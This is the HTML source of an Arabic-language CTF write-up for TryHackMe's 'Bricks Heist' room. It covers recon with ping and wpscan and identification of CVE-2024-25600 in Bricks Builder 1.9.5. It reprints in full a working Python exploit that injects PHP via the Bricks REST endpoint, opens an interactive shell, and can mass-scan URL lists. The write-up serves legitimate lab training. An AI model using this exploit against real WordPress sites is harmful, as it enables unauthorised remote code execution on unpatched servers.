@@ -1,0 +1,919 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+  <meta name="theme-color" content="#07101f">
+  <meta name="color-scheme" content="dark light">
+  <meta name="description" content="تقرير TryHackMe: TryHack3M Bricks Heist؛ تحليل WordPress وBricks Builder، والتحقيق في خدمة تعدين مشبوهة وتتبع معاملات Bitcoin.">
+  <title>TryHack3M: Bricks Heist | Ft7y.Sec</title>
+  <link rel="canonical" href="https://fysoul22.github.io/ft7.cv.github.io/ctfs/bricks-heist.html">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://fysoul22.github.io/ft7.cv.github.io/ctfs/bricks-heist.html">
+  <meta property="og:title" content="TryHack3M: Bricks Heist | Ft7y.Sec">
+  <meta property="og:description" content="تقرير تقني لغرفة TryHackMe يجمع بين اختبار تطبيق ويب والتحقيق الجنائي الرقمي وتتبع محفظة Bitcoin.">
+  <meta property="og:image" content="https://fysoul22.github.io/ft7.cv.github.io/assets/images/ctfs/bricks-heist-01.png">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="TryHack3M: Bricks Heist | Ft7y.Sec">
+  <meta name="twitter:description" content="تقرير تقني لغرفة TryHackMe يجمع بين اختبار تطبيق ويب والتحقيق الجنائي الرقمي وتتبع محفظة Bitcoin.">
+  <meta name="twitter:image" content="https://fysoul22.github.io/ft7.cv.github.io/assets/images/ctfs/bricks-heist-01.png">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;500;600;700&family=Tajawal:wght@300;400;500;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/aos/2.3.4/aos.css">
+  <link rel="stylesheet" href="../style.css?v=20261010-market-glass">
+  <link rel="icon" href="../avatar.png" type="image/png">
+</head>
+<body>
+  <a class="skip-link" href="#main-content">تخطي إلى المحتوى</a>
+  <div class="scroll-progress" id="scroll-progress" aria-hidden="true"></div>
+  <div class="page-noise" aria-hidden="true"></div>
+  <canvas id="particles-canvas"></canvas>
+  <aside class="market-strip" data-market-ticker aria-label="أسعار العملات التقديرية">
+    <div class="market-strip-inner">
+      <div class="market-brand"><span class="market-live-dot" aria-hidden="true"></span><span>مؤشرات السوق</span><small>تحديث كل ساعة</small></div>
+      <ul class="market-assets">
+        <li class="market-asset" data-market="BTC"><button class="market-asset-button" type="button" aria-label="بيتكوين BTC" aria-expanded="false"><img class="market-coin" src="../assets/images/market/btc.svg" alt="" aria-hidden="true" width="18" height="18"><span class="market-label"><span class="market-code">BTC</span><span class="market-name">بيتكوين</span></span><strong data-price dir="ltr">—</strong></button></li>
+        <li class="market-asset" data-market="ETH"><button class="market-asset-button" type="button" aria-label="إيثيريوم ETH" aria-expanded="false"><img class="market-coin" src="../assets/images/market/eth.svg" alt="" aria-hidden="true" width="18" height="18"><span class="market-label"><span class="market-code">ETH</span><span class="market-name">إيثيريوم</span></span><strong data-price dir="ltr">—</strong></button></li>
+        <li class="market-asset" data-market="SOL"><button class="market-asset-button" type="button" aria-label="سولانا SOL" aria-expanded="false"><img class="market-coin" src="../assets/images/market/sol.svg" alt="" aria-hidden="true" width="18" height="18"><span class="market-label"><span class="market-code">SOL</span><span class="market-name">سولانا</span></span><strong data-price dir="ltr">—</strong></button></li>
+        <li class="market-asset" data-market="BNB"><button class="market-asset-button" type="button" aria-label="بي إن بي BNB" aria-expanded="false"><img class="market-coin" src="../assets/images/market/bnb.svg" alt="" aria-hidden="true" width="18" height="18"><span class="market-label"><span class="market-code">BNB</span><span class="market-name">بي إن بي</span></span><strong data-price dir="ltr">—</strong></button></li>
+        <li class="market-asset" data-market="XMR"><button class="market-asset-button" type="button" aria-label="مونيرو XMR" aria-expanded="false"><img class="market-coin" src="../assets/images/market/xmr.svg" alt="" aria-hidden="true" width="18" height="18"><span class="market-label"><span class="market-code">XMR</span><span class="market-name">مونيرو</span></span><strong data-price dir="ltr">—</strong></button></li>
+        <li class="market-asset" data-market="EGP"><button class="market-asset-button" type="button" aria-label="الجنيه المصري EGP، سعر الجنيه الواحد بالدولار" aria-expanded="false"><span class="market-coin coin-egp" aria-hidden="true">EGP<br>ج.م</span><span class="market-label"><span class="market-code">EGP</span><span class="market-name">الجنيه المصري</span></span><strong data-price dir="ltr">—</strong></button></li>
+      </ul>
+      <div class="market-foot"><span data-market-status role="status" aria-live="polite">جارٍ جلب الأسعار…</span><span class="market-sources">أسعار USDT تقريبية بالدولار · <a href="https://www.binance.com/" target="_blank" rel="noopener noreferrer">Binance</a> · <a href="https://www.exchangerate.fun/docs/" target="_blank" rel="noopener noreferrer">ExchangeRate.fun</a></span></div>
+    </div>
+  </aside>
+  <header class="navbar" id="navbar">
+    <div class="logo"><a href="../index.html#home">Ft7y<span>.Sec</span></a></div>
+    <nav class="nav-links" id="nav-menu" aria-label="التنقل الرئيسي"><ul>
+      <li><a href="../index.html#home">الرئيسية</a></li>
+      <li><a href="../pentest.html">اختبار الاختراق</a></li>
+      <li><a href="../appsec.html">أمن التطبيقات</a></li>
+      <li><a href="../automation.html">البرمجة والأتمتة</a></li>
+      <li><a href="../systems-labs.html">الأنظمة والمعامل</a></li>
+      <li><a href="../writeups.html">CTF Write-ups</a></li>
+      <li><a href="../index.html#contact">تواصل معي</a></li>
+    </ul></nav>
+    <div class="nav-actions">
+      <button id="theme-toggle" class="btn-secondary" type="button" title="تبديل الوضع" aria-label="تبديل الوضع"><i class="fa-solid fa-moon"></i></button>
+      <button class="mobile-toggle" id="mobile-toggle" type="button" aria-label="القائمة"><i class="fa-solid fa-bars"></i></button>
+    </div>
+  </header>
+  <main id="main-content" class="subpage-container ctf-report-page">
+    <article class="ctf-report-article">
+      <header class="subpage-hero ctf-report-hero" data-aos="fade-up">
+        <nav class="breadcrumb-nav" aria-label="مسار التنقل"><a href="../index.html"><i class="fa-solid fa-house"></i> الرئيسية</a><span class="sep">/</span><a href="../writeups.html#section-thm">تقارير TryHackMe</a><span class="sep">/</span><span class="current">Bricks Heist</span></nav>
+        <div class="writeup-header"><span class="platform-tag thm"><i class="fa-solid fa-fire"></i> TryHackMe</span><span class="ctf-directory-label"><i class="fa-solid fa-shield-halved"></i> مختبر تدريبي مصرح</span></div>
+        <h1 class="subpage-hero-title">TryHack3M: Bricks Heist</h1>
+        <p class="subpage-hero-desc">من ثغرة في WordPress إلى أدلة تعدين خبيث: تقرير يجمع استطلاع الويب، تحليل العمليات والخدمات، فك الترميز، وتتبع معاملات Bitcoin.</p>
+        <a href="../writeups.html#section-thm" class="btn-outline ctf-back-link"><i class="fa-solid fa-arrow-right"></i> العودة إلى تقارير TryHackMe</a>
+      </header>
+<div class="ctf-report-content" data-aos="fade-up">
+        <p class="ctf-callout"><strong>نطاق التقرير:</strong> هذا التوثيق لغرفة TryHackMe والجهاز التدريبي المخصص لها. عنوان IP يتغير بين الجلسات؛ استخدم عنوان الغرفة الحالي فقط.</p>
+        <h2>بسم الله الرحمن الرحيم<br>                                                     المقدمة             {color="green"}</h2>
+        <figure class="ctf-report-figure"><img src="../assets/images/ctfs/bricks-heist-01.png" alt="لقطة شاشة من تقرير TryHack3M: Bricks Heist" loading="lazy"><figcaption>لقطة شاشة 1 من المصدر.</figcaption></figure>
+        <blockquote><strong>من ثلاثة ملايين طوبة إلى ثلاثة ملايين معاملة!<br><br>كانت شركة بريك برس ميديا تعمل على تصميم قالب ويب جديد كليًا يُمثل جدارًا شهيرًا باستخدام ثلاثة ملايين بايت من الطوب. يُلازم العميل مورفي سوء الحظ. وها نحن ذا من جديد: تم اختراق الخادم، وفقدوا إمكانية الوصول إليه.<br>هل يمكنك اختراق الخادم وتحديد ما حدث هناك؟<br><br>ملاحظة: أضف MACHINE_IP bricks.thm إلى ملف /etc/hosts الخاص بك.   </strong><strong>    </strong></blockquote>
+        <figure class="ctf-report-figure"><img src="../assets/images/ctfs/bricks-heist-02.png" alt="لقطة شاشة من تقرير TryHack3M: Bricks Heist" loading="lazy"><figcaption>لقطة شاشة 2 من المصدر.</figcaption></figure>
+        <p>	كانت هذه الكلمات هي كل ما يمكنك الحصول عليه من معلومات في مرحلتك الحالية 
+	سنحلل غرفة TryHackMe – TryHack3M: Bricks Heist خطوة بخطوة، باعتبارها تدريبًا عمليًا على اختبار الاختراق الأخلاقي والتحقيق الجنائي الرقمي وتتبع حركة الاموال عبر ال Blockchain<br>التلميح الاول الذي نراه مع بداية التحدي وبعد قراءة اسم الغرفة هو :
+بحسب وصف الغرفة، التحدي يجمع بين استغلال ثغرة في <strong>WordPress </strong>والتحقيق الجنائي الرقمي (Digital Forensics) لتحديد آثار تعدين العملات المشفرة وربط المحفظة بمجموعة تهديدات<br>وهذه الاسئلة التي يجب الحصول على اجابات لها جميعا عند انتهاء هذه الغرفة :<br><a href="https://tryhackme.com/room/tryhack3mbricksheist" target="_blank" rel="noopener noreferrer">TryHack3M: Bricks Heist</a>
+الاسئلة هي :1- What is the content of the hidden .txt file in the web folder?<br>2-What is the name of the suspicious process?<br>3-What is the service name affiliated with the suspicious process?<br>4.-What is the log file name of the miner instance?<br>5-What is the wallet address of the miner instance?<br>6-The wallet address used has been involved in transactions between wallets belonging to which threat group? {color="blue_bg"}</p>
+        <aside class="ctf-callout">
+        <p>	الأسئلة هي: 1- ما محتوى ملف .txt المخفي في مجلد الويب؟</p>
+        <ol class="ctf-report-list">
+        <li>ما اسم العملية المشبوهة؟</li>
+        <li>ما اسم الخدمة المرتبطة بالعملية المشبوهة؟</li>
+        <li>ما اسم ملف سجل برنامج التعدين؟</li>
+        <li>ما عنوان محفظة برنامج التعدين؟</li>
+        <li>ما هي المجموعة التي تم استخدام عنوان المحفظة هذا في معاملات بين محافظ تابعة لها؟</li>
+        </ol>
+        </aside>
+        <h2><strong>بعد تشغيل الجهاز الهدف نجد المعلومات التالية :</strong></h2>
+        <ul class="ctf-report-list">
+        <li>عنوان الهدف: <code>10.114.177.111             من الطبيعي ان تجد عنوان اخر لديك </code> </li>
+        <li>اسم النطاق: <code>bricks.thm             لا تنسى اضافة اسم النطاق الى ملف /etc/hosts</code></li>
+        <p>شغل ال <strong>VPN </strong>و اتصل بالالة  ثم اختبر اتصال جهازك بنفس الشبكة الي عليها الهدف :</p>
+        </ul>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>ping 10.114.177.111                           
+PING 10.114.177.111 (10.114.177.111) 56(84) bytes of data.
+64 bytes from 10.114.177.111: icmp_seq=1 ttl=62 time=60.0 ms
+64 bytes from 10.114.177.111: icmp_seq=2 ttl=62 time=57.9 ms
+^C
+يجب ان ترا شيئا كهذا ----&gt;</code></pre></section>
+        <p>وبعد الفحص الاولي على عنوان الهدف ستحصل على بعض المعلومات المفيدة   :</p>
+        <figure class="ctf-report-figure"><img src="../assets/images/ctfs/bricks-heist-03.png" alt="لقطة شاشة من تقرير TryHack3M: Bricks Heist" loading="lazy"><figcaption>لقطة شاشة 3 من المصدر.</figcaption></figure>
+        <p>0pen ports : 80 & 443 & 3306</p>
+        <aside class="ctf-callout">
+        <p>	<strong>بيانات صفحة المشروع تسجل الهدف </strong><strong><code>10.114.177.111</code></strong><strong>، وواجهة ويب Apache عبر HTTPS على المنفذ 443، وWordPress 6.5، وقالب Bricks Builder 1.9.5. النسخة المسجلة تقع ضمن النطاق المتأثر بـ </strong><strong><code>CVE-2024-25600</code></strong><strong>: سجل NVD يصفها كحقن شيفرة في Bricks Builder ويذكر الإصدارات حتى 1.9.6 ضمن المتأثرة؛ وتؤكد Bricks أن الإصلاح الأول صدر في 1.9.6.1 يوم 13 فبراير 2024.</strong></p>
+        </aside>
+        <figure class="ctf-report-figure"><img src="../assets/images/ctfs/bricks-heist-04.png" alt="لقطة شاشة من تقرير TryHack3M: Bricks Heist" loading="lazy"><figcaption>لقطة شاشة 4 من المصدر.</figcaption></figure>
+        <figure class="ctf-report-figure"><img src="../assets/images/ctfs/bricks-heist-05.png" alt="لقطة شاشة من تقرير TryHack3M: Bricks Heist" loading="lazy"><figcaption>لقطة شاشة 5 من المصدر.</figcaption></figure>
+        <ul class="ctf-report-list">
+        <li>نظام الويب: Apache على HTTPS، المنفذ <code>443</code></li>
+        <li>نظام إدارة المحتوى: WordPress <code>6.5</code></li>
+        <li>القالب: Bricks Builder <code>1.9.5</code></li>
+        <p>للتعرف على مكونات ال wordpress قمت بتشغيل الامر <br>  ➖  <strong>wpscan --url https://bricks.thm/ --disable-tls-checks --enumerate ap,at</strong></p>
+        <li><code>-url</code>: عنوان موقع WordPress المستهدف.</li>
+        <li><code>-disable-tls-checks</code>: تجاوز التحقق من شهادة TLS.</li>
+        <li><code>-enumerate ap,at</code>: محاولة تعداد الإضافات والقوالب المكتشفة.</li>
+        </ul>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">bash</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code> wpscan --url https://bricks.thm/ --disable-tls-checks --enumerate ap,at
+_______________________________________________________________
+         __          _______   _____
+         \ \        / /  __ \ / ____|
+          \ \  /\  / /| |__) | (___   ___  __ _ _ __ ®
+           \ \/  \/ / |  ___/ \___ \ / __|/ _` | '_ \
+            \  /\  /  | |     ____) | (__| (_| | | | |
+             \/  \/   |_|    |_____/ \___|\__,_|_| |_|
+
+         WordPress Security Scanner by the WPScan Team
+                         Version 3.8.28
+       Sponsored by Automattic - https://automattic.com/
+       @_WPScan_, @ethicalhack3r, @erwan_lr, @firefart
+_______________________________________________________________
+
+[+] URL: https://bricks.thm/ [10.114.177.111]
+[+] Started: Sun Oct 11 00:35:36 2026
+
+Interesting Finding(s):
+
+[+] Headers
+ | Interesting Entry: server: Apache
+ | Found By: Headers (Passive Detection)
+ | Confidence: 100%
+
+[+] robots.txt found: https://bricks.thm/robots.txt
+ | Interesting Entries:
+ |  - /wp-admin/
+ |  - /wp-admin/admin-ajax.php
+ | Found By: Robots Txt (Aggressive Detection)
+ | Confidence: 100%
+
+[+] XML-RPC seems to be enabled: https://bricks.thm/xmlrpc.php
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 100%
+ | References:
+ |  - http://codex.wordpress.org/XML-RPC_Pingback_API
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_ghost_scanner/
+ |  - https://www.rapid7.com/db/modules/auxiliary/dos/http/wordpress_xmlrpc_dos/
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_xmlrpc_login/
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_pingback_access/
+
+[+] WordPress readme found: https://bricks.thm/readme.html
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 100%
+
+[+] The external WP-Cron seems to be enabled: https://bricks.thm/wp-cron.php
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 60%
+ | References:
+ |  - https://www.iplocation.net/defend-wordpress-from-ddos
+ |  - https://github.com/wpscanteam/wpscan/issues/1299
+
+[+] WordPress version 6.5 identified (Insecure, released on 2024-04-02).
+ | Found By: Rss Generator (Passive Detection)
+ |  - https://bricks.thm/feed/, &lt;generator&gt;https://wordpress.org/?v=6.5&lt;/generator&gt;
+ |  - https://bricks.thm/comments/feed/, &lt;generator&gt;https://wordpress.org/?v=6.5&lt;/generator&gt;
+
+[+] WordPress theme in use: bricks
+ | Location: https://bricks.thm/wp-content/themes/bricks/
+ | Readme: https://bricks.thm/wp-content/themes/bricks/readme.txt
+ | Style URL: https://bricks.thm/wp-content/themes/bricks/style.css
+ | Style Name: Bricks
+ | Style URI: https://bricksbuilder.io/
+ | Description: Visual website builder for WordPress....
+ | Author: Bricks
+ | Author URI: https://bricksbuilder.io/
+ |
+ | Found By: Urls In Homepage (Passive Detection)
+ | Confirmed By: Urls In 404 Page (Passive Detection)
+ |
+ | Version: 1.9.5 (80% confidence)
+ | Found By: Style (Passive Detection)
+ |  - https://bricks.thm/wp-content/themes/bricks/style.css, Match: 'Version: 1.9.5'
+
+[+] Enumerating All Plugins (via Passive Methods)
+
+[i] No plugins Found.
+
+[+] Enumerating All Themes (via Passive and Aggressive Methods)
+[+] Checking Theme Versions (via Passive and Aggressive Methods)
+
+[i] Theme(s) Identified:
+
+[+] bricks
+ | Location: https://bricks.thm/wp-content/themes/bricks/
+ | Readme: https://bricks.thm/wp-content/themes/bricks/readme.txt
+ | Style URL: https://bricks.thm/wp-content/themes/bricks/style.css
+ | Style Name: Bricks
+ | Style URI: https://bricksbuilder.io/
+ | Description: Visual website builder for WordPress....
+ | Author: Bricks
+ | Author URI: https://bricksbuilder.io/
+ |
+ | Found By: Urls In Homepage (Passive Detection)
+ | Confirmed By:
+ |  Urls In 404 Page (Passive Detection)
+ |  Known Locations (Aggressive Detection)
+ |   - https://bricks.thm/wp-content/themes/bricks/, status: 500
+ |
+ | Version: 1.9.5 (80% confidence)
+ | Found By: Style (Aggressive Detection)
+ |  - https://bricks.thm/wp-content/themes/bricks/style.css, Match: 'Version: 1.9.5'
+
+[!] No WPScan API Token given, as a result vulnerability data has not been output.
+[!] You can get a free API token with 25 daily requests by registering at https://wpscan.com/register
+
+[+] Finished: Sun Oct 11 01:05:18 2026
+[+] Requests Done: 33462
+[+] Cached Requests: 11
+[+] Data Sent: 8.528 MB
+[+] Data Received: 8.49 MB
+[+] Memory used: 355.785 MB
+[+] Elapsed time: 00:29:42</code></pre></section>
+        <aside class="ctf-callout">
+        <p>	<br><strong>الثغرة CVE-2024-25600 مرتبطة بإصدارات متأثرة من Bricks Builder، وتُعرف بإمكانية تنفيذ أوامر عن بُعد في ظروف معينة. اكتشاف الإصدار </strong><strong><code>1.9.5</code></strong><strong> يجعل هذه الثغرة فرضية تستحق التحقق، لكنه ليس إثباتًا مستقلًا على قابلية الاستغلال في الهدف</strong></p>
+        </aside>
+        <ul class="ctf-report-list">
+        <li>الثغرة المراد التحقق منها: <code>CVE-2024-25600</code>، المرتبطة بتنفيذ الأوامر عن بُعد (RCE).</li>
+        <p> كان هدفي تحقيق الانتقال من أثر الويب إلى سلوك النظام: العثور على الملف المخفي، تحديد العملية المشبوهة وخدمة systemd التي تشغّلها، وفحص ملف إعداد/سجل التعدين، ثم فك الحقل المشفر واستخدام عنوان Bitcoin كنقطة بدء لتحليل المعاملات. قائمة الغرفة الرسمية تؤكد ترتيب هذه الأسئلة،  <a href="https://tryhackme.com/room/tryhack3mbricksheist" target="_blank" rel="noopener noreferrer">أسئلة الغرفة الرسمية</a></p>
+        <li>يصف NVD المشكلة بأنها <strong>Code Injection</strong> (حقن شيفرة)، ويذكر أن Bricks Builder حتى 1.9.6 متأثر. لذلك النسخة المسجلة في الصفحة، 1.9.5، تقع ضمن النطاق المتأثر.</li>
+        <li>بيانات تقييم CNA التي يعرضها NVD هي CVSS 3.1 بدرجة 10.0، مع متجه يتضمن وصولًا عبر الشبكة ومن دون صلاحية أو تفاعل مستخدم؛ لا يقدّم NVD درجة أساسية مستقلة من NIST في صفحة السجل الحالية.</li>
+        <li>تذكر Bricks أن إصلاح الطوارئ للثغرة صدر في 1.9.6.1، ثم أضاف 1.9.7 تقوية أوسع لتنفيذ الشيفرة، بما فيها تعطيله افتراضيًا وتوقيع الشيفرة عند تفعيله. <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-25600" target="_blank" rel="noopener noreferrer">NVD</a> · <a href="https://bricksbuilder.io/release/bricks-1-9-7" target="_blank" rel="noopener noreferrer">Bricks 1.9.7</a> · <a href="https://academy.bricksbuilder.io/builder/features/bricks-rce/" target="_blank" rel="noopener noreferrer">Bricks: إصلاح واستعادة المواقع</a></li>
+        <li>قمت بالبحث عن اثبات المفهوم الخاص بالثغرة وقمت بتنزيل نسخة من كود الاستغلال  واعدت تسميتها <br><code>ft7-bricks-exploit.py</code></li>
+        </ul>
+        <section class="ctf-code-block"><div class="ctf-code-toolbar"><span dir="ltr">python</span><button type="button" class="ctf-copy-code" aria-label="نسخ الكود"><i class="fa-regular fa-copy" aria-hidden="true"></i></button></div><pre dir="ltr"><code>import re
+import warnings
+import argparse
+import requests
+
+from rich.console import Console
+from alive_progress import alive_bar
+from prompt_toolkit import PromptSession, HTML
+from prompt_toolkit.history import InMemoryHistory
+from bs4 import BeautifulSoup, MarkupResemblesLocatorWarning
+from concurrent.futures import ThreadPoolExecutor, as_completed
+
+
+warnings.filterwarnings(&quot;ignore&quot;, category=MarkupResemblesLocatorWarning, module=&quot;bs4&quot;)
+warnings.filterwarnings(
+    &quot;ignore&quot;, category=requests.packages.urllib3.exceptions.InsecureRequestWarning
+)
+
+
+class Code:
+    def __init__(self, url, payload_type, only_rce=False, verbose=True, pretty=False):
+        self.url = url
+        self.pretty = pretty
+        self.verbose = verbose
+        self.console = Console()
+        self.only_rce = only_rce
+        self.nonce = self.fetch_nonce()
+        self.payload_type = payload_type
+
+    def fetch_nonce(self):
+        try:
+            response = requests.get(self.url, verify=False, timeout=20)
+            response.raise_for_status()
+            soup = BeautifulSoup(response.text, &quot;html.parser&quot;)
+            script_tag = soup.find(&quot;script&quot;, id=&quot;bricks-scripts-js-extra&quot;)
+            if script_tag:
+                match = re.search(r'&quot;nonce&quot;:&quot;([a-f0-9]+)&quot;', script_tag.string)
+                if match:
+                    return match.group(1)
+        except Exception:
+            pass
+
+    def send_request(self, postId=&quot;1&quot;, command=&quot;whoami&quot;):
+        headers = {&quot;Content-Type&quot;: &quot;application/json&quot;}
+        payload_command = f'throw new Exception(`{command}` . &quot;END&quot;);'
+
+        base_element = {
+            &quot;postId&quot;: postId,
+            &quot;nonce&quot;: self.nonce,
+        }
+
+        query_settings = {
+            &quot;useQueryEditor&quot;: True,
+            &quot;queryEditor&quot;: payload_command,
+        }
+
+        payload_templates = {
+            &quot;carousel&quot;: {
+                **base_element,
+                &quot;element&quot;: {
+                    &quot;name&quot;: &quot;carousel&quot;,
+                    &quot;settings&quot;: {&quot;type&quot;: &quot;posts&quot;, &quot;query&quot;: query_settings},
+                },
+            },
+            &quot;container&quot;: {
+                **base_element,
+                &quot;element&quot;: {
+                    &quot;name&quot;: &quot;container&quot;,
+                    &quot;settings&quot;: {&quot;hasLoop&quot;: &quot;true&quot;, &quot;query&quot;: query_settings},
+                },
+            },
+            &quot;generic&quot;: {
+                **base_element,
+                &quot;element&quot;: &quot;1&quot;,
+                &quot;loopElement&quot;: {
+                    &quot;settings&quot;: {&quot;query&quot;: query_settings},
+                },
+            },
+            &quot;code&quot;: {
+                **base_element,
+                &quot;element&quot;: {
+                    &quot;name&quot;: &quot;code&quot;,
+                    &quot;settings&quot;: {
+                        &quot;executeCode&quot;: &quot;true&quot;,
+                        &quot;code&quot;: f&quot;&lt;?php {payload_command} ?&gt;&quot;,
+                    },
+                },
+            },
+        }
+
+        json_data = payload_templates.get(self.payload_type)
+        if self.pretty:
+            endpoint = f&quot;{self.url}/wp-json/bricks/v1/render_element&quot;
+        else:
+            endpoint = f&quot;{self.url}/?rest_route=/bricks/v1/render_element&quot;
+
+        req = requests.post(
+            endpoint,
+            headers=headers,
+            json=json_data,
+            verify=False,
+            timeout=20,
+        )
+        return req
+
+    def process_response(self, response):
+        if response and response.status_code == 200:
+            try:
+                json_response = response.json()
+                html_content = json_response.get(&quot;data&quot;, {}).get(&quot;html&quot;, None)
+            except ValueError:
+                html_content = response.text
+
+            if html_content:
+                match = re.search(r&quot;Exception: (.*?)END&quot;, html_content, re.DOTALL)
+                if match:
+                    extracted_text = match.group(1).strip()
+                    if extracted_text == &quot;&quot;:
+                        return True, html_content, False
+                    else:
+                        return True, extracted_text, True
+                else:
+                    return True, html_content, False
+        return False, None, False
+
+    def interactive_shell(self):
+        session = PromptSession(history=InMemoryHistory())
+        self.custom_print(&quot;Shell is ready, please type your commands UwU&quot;, &quot;!&quot;)
+
+        while True:
+            try:
+                cmd = session.prompt(HTML(&quot;&lt;ansired&gt;&lt;b&gt;# &lt;/b&gt;&lt;/ansired&gt;&quot;))
+                match cmd.lower():
+                    case &quot;exit&quot;:
+                        break
+                    case &quot;clear&quot;:
+                        self.console.clear()
+                    case _:
+                        response = self.send_request(command=cmd)
+                        (
+                            is_vuln,
+                            response_content,
+                            regex_success,
+                        ) = self.process_response(response)
+                        if is_vuln and regex_success:
+                            print(response_content, &quot;\n&quot;)
+                        else:
+                            self.custom_print(
+                                &quot;No valid response received or target not vulnerable.&quot;,
+                                &quot;-&quot;,
+                            )
+
+            except KeyboardInterrupt:
+                break
+
+    def check_vulnerability(self):
+        try:
+            response = self.send_request()
+            is_vuln, content, regex_success = self.process_response(response)
+
+            if is_vuln:
+                if regex_success:
+                    self.custom_print(
+                        f&quot;{self.url} is vulnerable to CVE-2024-25600. Command output: {content}&quot;,
+                        &quot;+&quot;,
+                    )
+                else:
+                    self.custom_print(
+                        f&quot;{self.url} is vulnerable to CVE-2024-25600 with successful auth bypass, but RCE was not achieved.&quot;,
+                        &quot;!&quot;,
+                    ) if not self.only_rce else None
+                return True, content, regex_success
+            else:
+                self.custom_print(
+                    f&quot;{self.url} is not vulnerable to CVE-2024-25600.&quot;, &quot;-&quot;
+                ) if self.verbose else None
+                return False, None, False
+        except Exception as e:
+            self.custom_print(
+                f&quot;Error checking vulnerability: {e}&quot;, &quot;-&quot;
+            ) if self.verbose else None
+            return False, None, False
+
+    def custom_print(self, message: str, header: str) -&gt; None:
+        header_colors = {&quot;+&quot;: &quot;green&quot;, &quot;-&quot;: &quot;red&quot;, &quot;!&quot;: &quot;yellow&quot;, &quot;*&quot;: &quot;blue&quot;}
+        self.console.print(
+            f&quot;[bold {header_colors.get(header, 'white')}][{header}][/bold {header_colors.get(header, 'white')}] {message}&quot;
+        )
+
+
+def scan_url(url, payload_type, output_file=None, only_rce=False, pretty=False):
+    code_instance = Code(
+        url, payload_type=payload_type, only_rce=only_rce, verbose=False, pretty=pretty
+    )
+    if code_instance.nonce:
+        is_vuln, html_content, is_rce_success = code_instance.check_vulnerability()
+        if is_vuln and (not only_rce or is_rce_success):
+            if output_file:
+                with open(output_file, &quot;a&quot;) as file:
+                    file.write(f&quot;{url}\n&quot;)
+            return True
+    return False
+
+
+def main():
+    parser = argparse.ArgumentParser(
+        description=&quot;Check for CVE-2024-25600 vulnerability&quot;
+    )
+    parser.add_argument(
+        &quot;--url&quot;, &quot;-u&quot;, help=&quot;URL to fetch nonce from and check vulnerability&quot;
+    )
+    parser.add_argument(
+        &quot;--list&quot;,
+        &quot;-l&quot;,
+        help=&quot;Path to a file containing a list of URLs to check for vulnerability&quot;,
+        default=None,
+    )
+    parser.add_argument(
+        &quot;--output&quot;,
+        &quot;-o&quot;,
+        help=&quot;File to write vulnerable URLs to&quot;,
+        default=None,
+    )
+
+    parser.add_argument(
+        &quot;--payload-type&quot;,
+        &quot;-p&quot;,
+        choices=[&quot;carousel&quot;, &quot;container&quot;, &quot;generic&quot;, &quot;code&quot;],
+        default=&quot;code&quot;,
+        help=&quot;Type of payload to send (generic, code, carousel or container)&quot;,
+    )
+    parser.add_argument(
+        &quot;--only-rce&quot;,
+        action=&quot;store_true&quot;,
+        help=&quot;Only display and record URLs where RCE is confirmed&quot;,
+    )
+    parser.add_argument(
+        &quot;--pretty&quot;,
+        action=&quot;store_true&quot;,
+        help=&quot;Use pretty URLs (e.g., /wp-json/...) for requests&quot;,
+    )
+
+    args = parser.parse_args()
+
+    if args.list:
+        urls = []
+        with open(args.list, &quot;r&quot;) as file:
+            urls = [line.strip() for line in file.readlines()]
+
+        with alive_bar(len(urls), enrich_print=False) as bar:
+            with ThreadPoolExecutor(max_workers=100) as executor:
+                future_to_url = {
+                    executor.submit(
+                        scan_url,
+                        url,
+                        args.payload_type,
+                        args.output,
+                        args.only_rce,
+                        args.pretty,
+                    ): url
+                    for url in urls
+                }
+                for future in as_completed(future_to_url):
+                    future_to_url[future]
+                    try:
+                        future.result()
+                    except Exception:
+                        pass
+                    finally:
+                        bar()
+
+    elif args.url:
+        code_instance = Code(args.url, args.payload_type, pretty=args.pretty)
+        if code_instance.nonce:
+            code_instance.custom_print(f&quot;Nonce found: {code_instance.nonce}&quot;, &quot;*&quot;)
+            is_vuln, html_content, is_rce_success = code_instance.check_vulnerability()
+            if is_vuln and is_rce_success:
+                code_instance.interactive_shell()
+            elif is_vuln and not args.only_rce:
+                code_instance.custom_print(f&quot;Debug:\n{html_content}&quot;, &quot;!&quot;)
+            else:
+                code_instance.custom_print(f&quot;No vulnerability found.&quot;, &quot;-&quot;)
+        else:
+            code_instance.custom_print(&quot;Nonce not found.&quot;, &quot;-&quot;)
+    else:
+        parser.print_help()
+
+
+if __name__ == &quot;__main__&quot;:
+    main()
+</code></pre></section>
+        <ul class="ctf-report-list">
+        <li>قمت بتشغيل الاستغلال على الهدف وحصلت بالفعل على shell لتنفيذ اوامر على الخادم </li>
+        <li>السكربت استخرج <code>Nonce</code>، وأعاد نتيجة الأمر <code>apache</code>، ثم فتح واجهة أوامر تفاعلية. هذا دليل عملي على تنفيذ الأمر داخل سياق خدمة الويب</li>
+        </ul>
